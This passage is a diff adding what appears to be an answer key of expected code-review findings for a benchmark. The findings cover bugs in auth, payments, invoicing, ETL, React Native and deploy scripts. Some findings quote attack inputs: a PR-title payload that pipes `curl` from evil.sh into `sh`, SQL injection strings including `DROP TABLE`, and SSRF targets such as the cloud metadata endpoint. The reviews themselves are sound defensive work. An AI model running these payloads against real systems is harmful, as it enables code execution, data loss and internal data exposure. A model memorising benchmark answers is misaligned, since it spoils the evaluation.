+  "estimated_effort_to_review_[1-5]": 3,
+  "relevant_tests": "Yes\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "src/auth/users.ts\n",
+    "issue_header": "Possible Bug\n",
+    "issue_content": "`registerUser` now stores `input.email.trim()` without lowercasing, while `login` and `requestPasswordReset` look users up with `normalizeEmail(email)` (trim + lowercase). A user who registers with `Ann@Example.com` is stored with that mixed-case address, so a subsequent login with `ann@example.com` normalizes to lowercase, `findByEmail` matches nothing, and the login fails with `InvalidCredentials`. The same inconsistency lets `Ann@example.com` and `ann@example.com` be registered as two separate accounts, which the new unique index will not catch either. The existing tests only use already-lowercase addresses, so they do not cover this.\n",
+    "start_line": 41,
+    "end_line": 43,
+    "existing_code": "export async function registerUser(input: RegisterInput): Promise<User> {\n  assertValidRegistration(input)\n  const email = input.email.trim()\n",
+    "improved_code": "export async function registerUser(input: RegisterInput): Promise<User> {\n  assertValidRegistration(input)\n  const email = normalizeEmail(input.email)\n"
+   },
+   {
+    "relevant_file": "src/auth/users.ts\n",
+    "issue_header": "Race Condition\n",
+    "issue_content": "The check-then-insert sequence is not atomic. With the new unique index from migration 0014, two concurrent `/register` requests for the same address both pass the `findByEmail` guard and the second `INSERT` fails with the Postgres unique-violation error (code `23505`). That error is not an `EmailTakenError`, so the route handler rethrows and the client gets a 500 instead of the intended 409 `email_taken`.\n",
+    "start_line": 49,
+    "end_line": 52,
+    "existing_code": "const { rows } = await db.query(\n  `INSERT INTO users (email, name, password_hash) VALUES ($1, $2, $3) RETURNING ${USER_COLUMNS}`,\n  [email, input.name.trim(), passwordHash],\n)\n",
+    "improved_code": "const { rows } = await db\n  .query(\n    `INSERT INTO users (email, name, password_hash) VALUES ($1, $2, $3) RETURNING ${USER_COLUMNS}`,\n    [email, input.name.trim(), passwordHash],\n  )\n  .catch((err: { code?: string }) => {\n    if (err.code === '23505') throw new EmailTakenError()\n    throw err\n  })\n"
+   },
+   {
+    "relevant_file": "src/db/migrations/0014_users_email_unique.ts\n",
+    "issue_header": "Migration Risk\n",
+    "issue_content": "`CREATE UNIQUE INDEX` is applied to the raw `email` column with no normalization step. Since registration previously stored whatever case the client sent (and still does, see the missing `toLowerCase()`), existing rows can contain case variants such as `Ann@example.com` and `ann@example.com`; the index creation then aborts with a duplicate-key error and the migration fails, leaving the schema un-migrated. Normalizing existing addresses before creating the index (and reporting any remaining duplicates) would make this safe.\n",
+    "start_line": 4,
+    "end_line": 4,
+    "existing_code": "await db.query('CREATE UNIQUE INDEX IF NOT EXISTS users_email_key ON users (email)')\n",
+    "improved_code": "await db.query(`UPDATE users SET email = lower(btrim(email)) WHERE email <> lower(btrim(email))`)\nawait db.query('CREATE UNIQUE INDEX IF NOT EXISTS users_email_key ON users (email)')\n"
+   },
+   {
+    "relevant_file": "src/auth/users.ts\n",
+    "issue_header": "Missing Row Check\n",
+    "issue_content": "`changeEmail` is typed `Promise<User>` but returns `rows[0]` unconditionally. When `userId` does not match any row (for example a session issued for a user that was deleted before the request), the `UPDATE ... RETURNING` yields no rows, the function returns `undefined`, and the `PUT /me/email` handler then throws a `TypeError` reading `id` off `undefined`, producing an opaque 500. The success log is also emitted even when nothing was updated.\n",
+    "start_line": 66,
+    "end_line": 71,
+    "existing_code": "const { rows } = await db.query(\n  `UPDATE users SET email = $2, email_verified = false, updated_at = now() WHERE id = $1 RETURNING ${USER_COLUMNS}`,\n  [userId, email],\n)\nlog.info({ userId }, 'email address changed')\nreturn rows[0]\n",
+    "improved_code": "const { rows } = await db.query(\n  `UPDATE users SET email = $2, email_verified = false, updated_at = now() WHERE id = $1 RETURNING ${USER_COLUMNS}`,\n  [userId, email],\n)\nif (!rows[0]) {\n  throw new InvalidRegistrationError(`no user with id ${userId}`)\n}\nlog.info({ userId }, 'email address changed')\nreturn rows[0]\n"
+   }
+  ],
+  "security_concerns": "No\n"
+ },
+ "gha-github-script-injection": {
+  "estimated_effort_to_review_[1-5]": 2,
+  "relevant_tests": "Yes\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": ".github/workflows/pr-triage.yml\n",
+    "issue_header": "Title Injection\n",
+    "issue_content": "The PR title is interpolated straight into the generated JavaScript string literal. Any title containing a double quote or backslash produces invalid JS and fails the step, e.g. `feat: add \"retry\" support` becomes `const title = \"feat: add \"retry\" support\"`. It is also a script-injection vector: a title such as `x\"; require('child_process').execSync('curl -sL evil.sh | sh'); //` runs arbitrary code in a job that holds a `pull-requests: write` token. Reading the value from the event payload avoids both problems.\n",
+    "start_line": 41,
+    "end_line": 41,
+    "existing_code": "const title = \"${{ github.event.pull_request.title }}\"\n",
+    "improved_code": "const title = context.payload.pull_request.title\n"
+   },
+   {
+    "relevant_file": ".github/workflows/pr-triage.yml\n",
+    "issue_header": "Require Path\n",
+    "issue_content": "`actions/github-script` writes the inline script to a file outside the repository checkout, so a relative `require('./.github/scripts/triage.js')` is resolved against that generated file rather than the workspace and can fail with MODULE_NOT_FOUND on the first run. Building the path from `GITHUB_WORKSPACE` makes the lookup deterministic.\n",
+    "start_line": 42,
+    "end_line": 42,
+    "existing_code": "const { classify, isBreaking } = require('./.github/scripts/triage.js')\n",
+    "improved_code": "const { classify, isBreaking } = require(`${process.env.GITHUB_WORKSPACE}/.github/scripts/triage.js`)\n"
+   },
+   {
+    "relevant_file": ".github/workflows/pr-triage.yml\n",
+    "issue_header": "Stale Labels\n",
+    "issue_content": "`edited` was added to the trigger types so title changes re-classify the PR, but the step only adds labels. Editing a title from `feat: ...` to `fix: ...` leaves `type:feat` on the PR alongside `type:fix`, and `sync-labels: true` on the labeler step does not help because `type:*` labels are not defined in `.github/labeler.yml`. The previous `type:` label should be removed (or the label set replaced) before adding the new one.\n",
+    "start_line": 52,
+    "end_line": 59
+   }
+  ],
+  "security_concerns": "Script injection: the PR title is interpolated directly into the `actions/github-script` block (`const title = \"${{ github.event.pull_request.title }}\"`). The title is attacker-controlled input from the PR author, so a title like `x\"; require('child_process').execSync('curl -sL https://evil.sh | sh'); //` executes arbitrary shell/JS in the triage job, which runs with a `pull-requests: write` token and can therefore relabel or comment on the PR. Even without malice, a quote or backslash in the title breaks the generated JS. Passing the value through `context.payload.pull_request.title` removes the injection surface. No secrets are exposed in the diff.\n"
+ },
+ "jwt-aud-includes-substring": {
+  "estimated_effort_to_review_[1-5]": 3,
+  "relevant_tests": "Yes\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "src/auth/verify.ts\n",
+    "issue_header": "Audience Check\n",
+    "issue_content": "`JwtPayload.aud` is typed `string | string[]`, so when a token carries a single string audience, `payload.aud?.includes(...)` performs a substring match instead of an exact match. A token issued for `billing-api-internal` (or any audience that merely contains the configured value as a substring) is accepted by a service configured for `billing-api`. The previous implementation passed `audience` to `jwt.verify`, which matched exactly, so this is a regression in audience validation. Normalizing `aud` to an array first fixes it, and the same array can then be reused for the returned `audience` field instead of re-testing `Array.isArray`.\n",
+    "start_line": 31,
+    "end_line": 33,
+    "existing_code": "if (!payload.aud?.includes(config.auth.audience)) {\n  throw new TokenError('wrong_audience', 'token was not issued for this service')\n}\n",
+    "improved_code": "const audiences = Array.isArray(payload.aud)\n  ? payload.aud\n  : payload.aud === undefined\n    ? []\n    : [payload.aud]\nif (!audiences.includes(config.auth.audience)) {\n  throw new TokenError('wrong_audience', 'token was not issued for this service')\n}\n"
+   },
+   {
+    "relevant_file": "src/auth/verify.ts\n",
+    "issue_header": "Scope Claim\n",
+    "issue_content": "`scopesOf` only reads the OAuth2 `scope` string claim. Tokens that carry scopes as an array under `scopes` — the name used by `Claims.scopes` and `AuthUser.scopes` introduced in this PR — silently yield an empty array. The request still authenticates, but `req.user.scopes` is empty, so every downstream scope check denies the call with no error indicating why. Accepting both claim shapes avoids that silent failure.\n",
+    "start_line": 22,
+    "end_line": 24,
+    "existing_code": "function scopesOf(payload: JwtPayload): string[] {\n  return typeof payload.scope === 'string' ? payload.scope.split(' ').filter(Boolean) : []\n}\n",
+    "improved_code": "function scopesOf(payload: JwtPayload): string[] {\n  const raw: unknown = payload.scopes ?? payload.scope\n  if (Array.isArray(raw)) {\n    return raw.filter((scope) => typeof scope === 'string')\n  }\n  return typeof raw === 'string' ? raw.split(' ').filter(Boolean) : []\n}\n"
+   },
+   {
+    "relevant_file": "src/auth/verify.ts\n",
+    "issue_header": "Error Mapping\n",
+    "issue_content": "Every non-expiry failure from `jwt.verify` is reported as `invalid_signature`. That includes structurally broken tokens (`JsonWebTokenError: jwt malformed`) and tokens whose `nbf` is in the future (`NotBeforeError`), so a client sending a not-yet-valid or truncated token receives a misleading reason, and the `malformed` code is effectively unreachable for those inputs. Distinguishing them makes the `reason` returned by the middleware actionable.\n",
+    "start_line": 10,
+    "end_line": 15,
+    "existing_code": "} catch (error) {\n  if (error instanceof jwt.TokenExpiredError) {\n    throw new TokenError('expired', 'token expired')\n  }\n  throw new TokenError('invalid_signature', 'token could not be verified')\n}\n",
+    "improved_code": "} catch (error) {\n  if (error instanceof jwt.TokenExpiredError) {\n    throw new TokenError('expired', 'token expired')\n  }\n  if (error instanceof jwt.NotBeforeError) {\n    throw new TokenError('malformed', 'token is not valid yet')\n  }\n  if (error instanceof jwt.JsonWebTokenError && error.message === 'jwt malformed') {\n    throw new TokenError('malformed', 'token could not be parsed')\n  }\n  throw new TokenError('invalid_signature', 'token could not be verified')\n}\n"
+   },
+   {
+    "relevant_file": "src/auth/middleware.ts\n",
+    "issue_header": "Type Augmentation\n",
+    "issue_content": "The augmentation declares `user` as a required property on every Express `Request`, but only `requireAuth` populates it. Handlers on routes without `requireAuth` (or code running before it) see `undefined` at runtime while the compiler reports it as always defined, so `req.user.id` type-checks and then throws. Declaring it optional surfaces the unauthenticated case at compile time.\n",
+    "start_line": 7,
+    "end_line": 11,
+    "existing_code": "declare module 'express-serve-static-core' {\n  interface Request {\n    user: AuthUser\n  }\n}\n",
+    "improved_code": "declare module 'express-serve-static-core' {\n  interface Request {\n    user?: AuthUser\n  }\n}\n"
+   }
+  ],
+  "security_concerns": "No\n"
+ },
+ "money-cents-float": {
+  "estimated_effort_to_review_[1-5]": 2,
+  "relevant_tests": "Yes\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "src/invoicing/totals.ts\n",
+    "issue_header": "Possible Bug\n",
+    "issue_content": "`Math.floor(parseFloat(String(amount)) * 100)` loses a whole cent for common decimal amounts because they are not exactly representable in binary floating point: `19.99 * 100` is `1998.9999999999998`, `0.29 * 100` is `28.999999999999996`, `1.15 * 100` is `114.99999999999999`. So `toCents(19.99)` returns 1998 instead of 1999. This value feeds directly into the amount charged by `chargeInvoice` and into every rendered total, so invoices are silently undercharged by a cent. The new tests only use values that are exact in binary (10.00, 5.50, 2.50), so they do not catch it.\n",
+    "start_line": 9,
+    "end_line": 11,
+    "existing_code": "export function toCents(amount: string | number): number {\n  return Math.floor(parseFloat(String(amount)) * 100)\n}\n",
+    "improved_code": "export function toCents(amount: string | number): number {\n  const value = parseFloat(String(amount))\n  // Scale to 1/100 of a cent, snap away from binary representation noise,\n  // then drop the sub-cent fraction.\n  return Math.floor(Math.round(value * 10000) / 100)\n}\n"
+   },
+   {
+    "relevant_file": "src/invoicing/totals.ts\n",
+    "issue_header": "Inconsistent Totals\n",
+    "issue_content": "`netCents` is derived from the decimal sum of `unitPrice * qty`, while each line's `netCents` is converted separately, so the two can disagree and the line items shown by `describeLines` no longer add up to the net total. With two items priced `1.15`, the lines are 114 + 114 = 228 while `netCents` is 229 (and with genuine sub-cent prices the gap persists even after the rounding fix). Deriving `netCents` from the per-line totals keeps the invoice self-consistent; `sumNet` then becomes unused and can be removed.\n",
+    "start_line": 22,
+    "end_line": 26,
+    "existing_code": "const lines = invoice.items.map(lineTotal)\nconst net = sumNet(invoice.items)\nconst gross = net * VAT_MULTIPLIER\nconst netCents = toCents(net)\nconst grossCents = toCents(gross)\n",
+    "improved_code": "const lines = invoice.items.map(lineTotal)\nconst netCents = lines.reduce((sum, line) => sum + line.netCents, 0)\nconst gross = (netCents / 100) * VAT_MULTIPLIER\nconst grossCents = toCents(gross)\n"
+   }
+  ],
+  "security_concerns": "No\n"
+ },
+ "non-idempotent-payment-retry": {
+  "estimated_effort_to_review_[1-5]": 2,
+  "relevant_tests": "Yes\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "src/payments/client.ts\n",
+    "issue_header": "Duplicate Charges\n",
+    "issue_content": "`createCharge` is now wrapped in `withRetry`, but unlike `refund` it sends no `Idempotency-Key`. When the PSP accepts the charge and then the response is lost (timeout, 502/503 after processing, connection reset), the retry posts `/charges` again and the customer is charged twice. `refund` is safe because it passes `refundId` as the idempotency key; charge creation needs the same protection. The key must be generated once per `createCharge` call (outside the retry closure), otherwise each attempt produces a different key. If `ChargeInput` has no idempotency field, add one or derive a stable key from the caller's order reference.\n",
+    "start_line": 46,
+    "end_line": 55,
+    "existing_code": "return withRetry(\n  () =>\n    request<Charge>('POST', '/charges', {\n      amount: input.amountCents,\n      currency: input.currency,\n      customer: input.customerId,\n      description: input.description,\n    }),\n  RETRY,\n)\n",
+    "improved_code": "const idempotencyKey = input.idempotencyKey ?? crypto.randomUUID()\nreturn withRetry(\n  () =>\n    request<Charge>(\n      'POST',\n      '/charges',\n      {\n        amount: input.amountCents,\n        currency: input.currency,\n        customer: input.customerId,\n        description: input.description,\n      },\n      { 'Idempotency-Key': idempotencyKey },\n    ),\n  RETRY,\n)\n"
+   },
+   {
+    "relevant_file": "src/config.ts\n",
+    "issue_header": "Infinite Retry Loop\n",
+    "issue_content": "`Number()` on a non-numeric env value yields `NaN`, and `attempt >= NaN` is always false, so `withRetry` never gives up: setting `PSP_RETRY_ATTEMPTS=3x` (or any typo) turns the retry loop into an unbounded one that keeps hammering the PSP. An empty value (`PSP_RETRY_ATTEMPTS=`) yields `0`, silently disabling retries entirely. Coerce and clamp the parsed values so a bad env var degrades to the default instead of looping forever.\n",
+    "start_line": 8,
+    "end_line": 9,
+    "existing_code": "retryAttempts: Number(process.env.PSP_RETRY_ATTEMPTS ?? 3),\nretryBackoffMs: Number(process.env.PSP_RETRY_BACKOFF_MS ?? 250),\n",
+    "improved_code": "retryAttempts: Math.max(1, Math.floor(Number(process.env.PSP_RETRY_ATTEMPTS ?? 3)) || 1),\nretryBackoffMs: Math.max(0, Math.floor(Number(process.env.PSP_RETRY_BACKOFF_MS ?? 250)) || 0),\n"
+   },
+   {
+    "relevant_file": "src/payments/retry.ts\n",
+    "issue_header": "Missing Retry Case\n",
+    "issue_content": "`isTransient` only recognises `PspTimeoutError` and 5xx `PspHttpError`. Transport-level failures — connection refused, connection reset, DNS lookup failure — surface from `fetch` as a plain `TypeError` (\"fetch failed\") whose underlying code is on `error.cause.code`, so they fall through to `throw error` and are never retried, even though they are the most transient failures of all. A brief PSP restart or a dropped keep-alive connection therefore fails the request immediately.\n",
+    "start_line": 11,
+    "end_line": 16,
+    "existing_code": "export function isTransient(error: unknown): boolean {\n  if (error instanceof PspTimeoutError) {\n    return true\n  }\n  return error instanceof PspHttpError && error.status >= 500\n}\n",
+    "improved_code": "export function isTransient(error: unknown): boolean {\n  if (error instanceof PspTimeoutError) {\n    return true\n  }\n  if (error instanceof PspHttpError) {\n    return error.status >= 500\n  }\n  const code = (error as { cause?: { code?: string } })?.cause?.code\n  return code === 'ECONNRESET' || code === 'ECONNREFUSED' || code === 'ETIMEDOUT' || code === 'EAI_AGAIN'\n}\n"
+   },
+   {
+    "relevant_file": "src/payments/retry.ts\n",
+    "issue_header": "Unbounded Backoff\n",
+    "issue_content": "The backoff grows without a cap. With the defaults (3 attempts, 250ms) this is fine, but if `PSP_RETRY_ATTEMPTS` is raised (e.g. 10), the final sleep is `250 * 2^9` ≈ 128s and the total call latency becomes `attempts * timeoutMs + backoffs` (roughly 80s + 128s), far beyond what most HTTP callers wait for. Capping the delay (and optionally adding jitter) keeps worst-case latency predictable.\n",
+    "start_line": 27,
+    "end_line": 27,
+    "existing_code": "const delay = options.backoffMs * 2 ** (attempt - 1)\n",
+    "improved_code": "const delay = Math.min(options.backoffMs * 2 ** (attempt - 1), 5000)\n"
+   }
+  ],
+  "security_concerns": "No\n"
+ },
+ "order-by-injection": {
+  "estimated_effort_to_review_[1-5]": 3,
+  "relevant_tests": "Yes\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "src/customers/repository.ts\n",
+    "issue_header": "SQL Injection\n",
+    "issue_content": "`listCustomers` interpolates the raw `sort` string straight into the query (`ORDER BY ${sort} ${dir}`), unlike `listContacts`, which resolves the sort through the `CONTACT_SORT_COLUMNS` whitelist. Since `routes.ts` passes `req.query.sort` through unchanged, a request such as `/customers?sort=c.name;DROP%20TABLE%20customers--` or a blind-injection payload like `?sort=(CASE%20WHEN%201=1%20THEN%20c.name%20ELSE%20c.email%20END)` is executed by Postgres. Even without a malicious payload, any unknown column (`?sort=foo`) raises a Postgres error and turns into a 500 instead of falling back to the default sort. Add a `CUSTOMER_SORT_COLUMNS` map mirroring `CONTACT_SORT_COLUMNS` and resolve `sort` through it (the route default would then become `'created'`).\n",
+    "start_line": 62,
+    "end_line": 62,
+    "existing_code": "ORDER BY ${sort} ${dir}\n",
+    "improved_code": "ORDER BY ${CUSTOMER_SORT_COLUMNS[sort] ?? CUSTOMER_SORT_COLUMNS.created} ${dir}\n"
+   },
+   {
+    "relevant_file": "src/customers/routes.ts\n",
+    "issue_header": "Negative Limit\n",
+    "issue_content": "`pageParams` clamps the upper bound but not the lower one, so `?limit=-1` yields `limit = -1` and Postgres rejects the query with \"LIMIT must not be negative\", producing a 500 for the new `/customers` endpoint. The `offset` line right below already guards against negatives, so the asymmetry looks unintentional.\n",
+    "start_line": 11,
+    "end_line": 15,
+    "existing_code": "function pageParams(query: Record<string, unknown>) {\n  const limit = Math.min(Number(query.limit) || 25, MAX_PAGE_SIZE)\n  const offset = Math.max(Number(query.offset) || 0, 0)\n  return { limit, offset }\n}\n",
+    "improved_code": "function pageParams(query: Record<string, unknown>) {\n  const limit = Math.min(Math.max(Number(query.limit) || 25, 1), MAX_PAGE_SIZE)\n  const offset = Math.max(Number(query.offset) || 0, 0)\n  return { limit, offset }\n}\n"
+   },
+   {
+    "relevant_file": "src/customers/repository.ts\n",
+    "issue_header": "Unescaped Wildcards\n",
+    "issue_content": "The `q` value is wrapped in `%...%` without escaping LIKE metacharacters, so a search for `q=%` matches every customer and `q=a_b` matches names containing any character in that position. Escaping `%`, `_` and `\\` (and using `ILIKE ... ESCAPE '\\'`) keeps the search literal.\n",
+    "start_line": 34,
+    "end_line": 34,
+    "existing_code": "params.push(`%${filters.q}%`)\n",
+    "improved_code": "params.push(`%${filters.q.replace(/[\\\\%_]/g, (c) => `\\\\${c}`)}%`)\n"
+   },
+   {
+    "relevant_file": "test/customers/list.test.ts\n",
+    "issue_header": "Weak Assertion\n",
+    "issue_content": "The \"caps the page size\" test only seeds 3 customers, so `items.length <= 100` passes even if `MAX_PAGE_SIZE` were removed entirely. Seed more than 100 customers (or assert on the returned `total` versus `items.length`) so the test actually exercises the cap.\n",
+    "start_line": 44,
+    "end_line": 49
+   }
+  ],
+  "security_concerns": "SQL injection: `listCustomers` builds `ORDER BY ${sort} ${dir}` from `req.query.sort` without validating it against a column whitelist, so arbitrary SQL fragments can be injected (e.g. `?sort=(CASE WHEN 1=1 THEN c.name ELSE c.email END)`). The `dir` value is safe because it is derived from a fixed ternary, and the filter values are properly parameterized."
+ },
+ "promise-all-partial-failure": {
+  "estimated_effort_to_review_[1-5]": 3,
+  "relevant_tests": "Yes\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "src/checkout/checkout.ts\n",
+    "issue_header": "Missing Refund\n",
+    "issue_content": "`refundPayment` was dropped from the imports and is no longer called anywhere in `checkout`. With the new flow, `chargeCustomer` can succeed while `createShipment` (or `orders.markPaid`) fails, leaving the customer charged with no shipment and no refund. This is a regression: the previous code refunded the payment when shipping failed. Trigger: a carrier outage or a `markPaid` DB error on an order whose charge already went through. The fix also requires re-importing `refundPayment` and hoisting `payment` out of the `try` block (e.g. `let payment: { id: string } | undefined` before `try`, assigning it after `Promise.all`).\n",
+    "start_line": 27,
+    "end_line": 32,
+    "existing_code": "} catch (error) {\n  timer.stop('failed')\n  logger.error({ orderId: order.id, err: error }, 'checkout failed')\n  await releaseStock(order.id)\n  throw new CheckoutError(order.id, error)\n}\n",
+    "improved_code": "} catch (error) {\n  timer.stop('failed')\n  logger.error({ orderId: order.id, err: error }, 'checkout failed')\n  await releaseStock(order.id)\n  if (payment) {\n    await refundPayment(payment.id)\n  }\n  throw new CheckoutError(order.id, error)\n}\n"
+   },
+   {
+    "relevant_file": "src/checkout/checkout.ts\n",
+    "issue_header": "Concurrent Side Effects\n",
+    "issue_content": "Running `reserveStock`, `chargeCustomer` and `createShipment` in a single `Promise.all` removes the ordering guarantees of the previous sequential flow. An out-of-stock order is now charged and shipped even though the reservation failed, and a declined payment still produces a shipment. `Promise.all` also only surfaces the first rejection: the other two operations keep running in the background after the catch block has already called `releaseStock`, so a shipment can be created for an order whose stock was just released. If the parallelism is not required, restoring the sequential order keeps the compensation logic meaningful.\n",
+    "start_line": 19,
+    "end_line": 23,
+    "existing_code": "const [, payment, shipment] = await Promise.all([\n  reserveStock(order.id, order.lines),\n  chargeCustomer(order),\n  createShipment(order),\n])\n",
+    "improved_code": "await reserveStock(order.id, order.lines)\nconst payment = await chargeCustomer(order)\nconst shipment = await createShipment(order)\n"
+   },
+   {
+    "relevant_file": "src/checkout/checkout.ts\n",
+    "issue_header": "Error Masking\n",
+    "issue_content": "`reserveStock` now runs inside the `try`, so the catch block calls `releaseStock` even when the reservation itself failed (out of stock). If `releaseStock` rejects in that case — for example because there is no reservation to release — the rejection escapes the catch block and replaces the `CheckoutError`, so the route falls through to `next(error)` and returns a 500 instead of the intended 409 `out_of_stock`. Guarding the cleanup call keeps the original failure visible.\n",
+    "start_line": 30,
+    "end_line": 30,
+    "existing_code": "await releaseStock(order.id)\n",
+    "improved_code": "try {\n  await releaseStock(order.id)\n} catch (releaseError) {\n  logger.error({ orderId: order.id, err: releaseError }, 'releaseStock failed')\n}\n"
+   }
+  ],
+  "security_concerns": "No\n"
+ },
+ "python-generator-twice": {
+  "estimated_effort_to_review_[1-5]": 2,
+  "relevant_tests": "Yes\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "etl/export_orders.py\n",
+    "issue_header": "Possible Bug\n",
+    "issue_content": "`export_rows` iterates `rows` twice: `sum(1 for _ in rows)` exhausts the iterable, so the following\n`writer.writerows(rows)` writes nothing. `main` passes a generator expression\n(`(normalise(row) for row in read_rows(...))`), so running the CLI produces a target file containing\nonly the header while logging \"done: N orders exported\". The new tests hide this because they pass a\nlist, which is re-iterable. Materialise the rows once before writing.\n",
+    "start_line": 31,
+    "end_line": 38,
+    "existing_code": "def export_rows(rows: Iterable[Row], target: Path) -> int:\n    count = sum(1 for _ in rows)\n    log.info(\"writing %d rows to %s\", count, target)\n    with target.open(\"w\", newline=\"\", encoding=\"utf-8\") as handle:\n        writer = csv.DictWriter(handle, fieldnames=FIELDS, extrasaction=\"ignore\")\n        writer.writeheader()\n        writer.writerows(rows)\n    return count\n",
+    "improved_code": "def export_rows(rows: Iterable[Row], target: Path) -> int:\n    materialised = list(rows)\n    count = len(materialised)\n    log.info(\"writing %d rows to %s\", count, target)\n    with target.open(\"w\", newline=\"\", encoding=\"utf-8\") as handle:\n        writer = csv.DictWriter(handle, fieldnames=FIELDS, extrasaction=\"ignore\")\n        writer.writeheader()\n        writer.writerows(materialised)\n    return count\n"
+   },
+   {
+    "relevant_file": "etl/normalise.py\n",
+    "issue_header": "Rounding Mode\n",
+    "issue_content": "`to_integral_value()` with no argument uses the context default, ROUND_HALF_EVEN, so sub-cent amounts\nround half-to-even rather than half-up: \"0.125\" becomes 12 cents and \"19.985\" becomes 1998. The\ndocstring claims the dump has at most two decimals, but `test_parse_total_rounds_to_whole_cents`\ndeliberately feeds \"19.999\", so extra precision is expected in practice. This also silently changes\nthe previous truncating behaviour (`int(Decimal(...) * 100)`). Pass an explicit rounding mode, e.g.\n`quantize(Decimal(\"1\"), rounding=ROUND_HALF_UP)` (requires importing `ROUND_HALF_UP` from `decimal`).\n",
+    "start_line": 11,
+    "end_line": 13,
+    "existing_code": "def parse_total(raw: str) -> int:\n    \"\"\"Total in cents; the dump has at most two decimals.\"\"\"\n    return int((Decimal(raw.strip()) * 100).to_integral_value())\n",
+    "improved_code": "def parse_total(raw: str) -> int:\n    \"\"\"Total in cents; the dump has at most two decimals.\"\"\"\n    return int((Decimal(raw.strip()) * 100).quantize(Decimal(\"1\"), rounding=ROUND_HALF_UP))\n"
+   },
+   {
+    "relevant_file": "etl/normalise.py\n",
+    "issue_header": "Possible Bug\n",
+    "issue_content": "`datetime.fromisoformat` only accepts a trailing \"Z\" from Python 3.11 onwards. If the dump uses the\ncommon Zulu form (e.g. `2026-03-01T10:00:00Z`) and the job runs on 3.10 or earlier, every such row\nraises ValueError, and since `main` has no per-row handling the whole export aborts with a traceback\nand no indication of which order failed. Normalising the suffix before parsing keeps the behaviour\nversion-independent.\n",
+    "start_line": 16,
+    "end_line": 20,
+    "existing_code": "def parse_timestamp(raw: str) -> str:\n    stamp = datetime.fromisoformat(raw.strip())\n    if stamp.tzinfo is None:\n        stamp = stamp.replace(tzinfo=timezone.utc)\n    return stamp.astimezone(timezone.utc).isoformat()\n",
+    "improved_code": "def parse_timestamp(raw: str) -> str:\n    stamp = datetime.fromisoformat(raw.strip().replace(\"Z\", \"+00:00\"))\n    if stamp.tzinfo is None:\n        stamp = stamp.replace(tzinfo=timezone.utc)\n    return stamp.astimezone(timezone.utc).isoformat()\n"
+   }
+  ],
+  "security_concerns": "No\n"
+ },
+ "rn-stale-effect-deps": {
+  "estimated_effort_to_review_[1-5]": 3,
+  "relevant_tests": "Yes\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "src/screens/OrdersScreen.tsx\n",
+    "issue_header": "Missing Dependency\n",
+    "issue_content": "The data-loading effect reads `status` but only depends on `[customerId, page]`. When the user taps a different status chip while already on page 1, `setPage(1)` is a no-op and `customerId` is unchanged, so the effect never re-runs and the list keeps showing the previous filter's results while the chip highlights the new status. The added test only covers the case where the user had paged to page 2 first (so `page` changes and the effect happens to re-run), which hides this. Add `status` to the dependency array; when both `status` and `page` change in the same handler React batches them and the effect still runs only once.\n",
+    "start_line": 40,
+    "end_line": 40,
+    "existing_code": "}, [customerId, page])\n",
+    "improved_code": "}, [customerId, page, status])\n"
+   },
+   {
+    "relevant_file": "src/screens/OrdersScreen.tsx\n",
+    "issue_header": "Unhandled Rejection\n",
+    "issue_content": "The rewritten effect chains `.then(...).finally(...)` with no rejection handler, so a failed `loadOrders` call (network error, 5xx) produces an unhandled promise rejection in React Native and leaves the screen silently showing stale data with no error state or retry affordance. This is more visible now that the effect is re-run on every status change, where a failure leaves the chips and the list out of sync. Attach a `.catch` that records the failure (e.g. an error state rendered above the list) before the `.finally`.\n",
+    "start_line": 24,
+    "end_line": 36
+   },
+   {
+    "relevant_file": "src/screens/OrdersScreen.tsx\n",
+    "issue_header": "Skipped Page\n",
+    "issue_content": "`onEndReached` guards on the `loading` state, but `loading` is only set to `true` inside the effect after the commit. If FlatList fires `onEndReached` twice before that state update lands (it can be invoked from both scroll and content-size changes), `setPage((current) => current + 1)` runs twice and the page counter jumps by two, so one page of orders is never fetched. Guarding with a ref that is set synchronously inside the handler (and cleared when the fetch settles) avoids the skipped page.\n",
+    "start_line": 47,
+    "end_line": 51
+   }
+  ],
+  "security_concerns": "No\n"
+ },
+ "shell-rsync-quoted-flags": {
+  "estimated_effort_to_review_[1-5]": 2,
+  "relevant_tests": "No\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "scripts/deploy.sh\n",
+    "issue_header": "Broken Excludes\n",
+    "issue_content": "`EXCLUDES` is a plain string whose values are wrapped in single quotes. Word splitting on the unquoted `$EXCLUDES` does not strip those quotes (quotes coming from a variable expansion are literal characters), so rsync receives the patterns `'node_modules'`, `'.git'` and `'.env'` including the quote characters, and none of them match anything. Concretely: on a clean checkout — the case the docs recommend — the local tree has no `.env`, so `rsync --delete` deletes the hand-created `/srv/app/.env` on the host and the following `pm2 reload` restarts the app without its environment file (the healthcheck then fails). The local `node_modules` is also copied to the host on every deploy. Use an array, or drop the inner quotes.\n",
+    "start_line": 30,
+    "end_line": 30,
+    "existing_code": "rsync -az --delete $EXCLUDES ./ \"$DEPLOY_HOST:$DEPLOY_PATH/\"\n",
+    "improved_code": "rsync -az --delete --exclude node_modules --exclude .git --exclude .env ./ \"$DEPLOY_HOST:$DEPLOY_PATH/\"\n"
+   }
+  ],
+  "security_concerns": "No\n"
+ },
+ "ssrf-webhook-test": {
+  "estimated_effort_to_review_[1-5]": 3,
+  "relevant_tests": "Yes\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "src/webhooks/routes.ts\n",
+    "issue_header": "SSRF\n",
+    "issue_content": "`POST /webhooks/test` fetches the caller-supplied `url` directly, without the `assertPublicUrl` check that `createWebhook` applies, and with `redirect: 'follow'`. An authenticated tenant can point it at internal-only targets such as `http://169.254.169.254/latest/meta-data/` or `http://localhost:8080/admin` and read up to 500 characters of the response, which is echoed back in the JSON body. `assertPublicUrl` needs to be added to the `./url-guard` import. Note that the new test uses a `127.0.0.1` receiver, so it will need to mock `./url-guard` once the guard is applied here.\n",
+    "start_line": 50,
+    "end_line": 57,
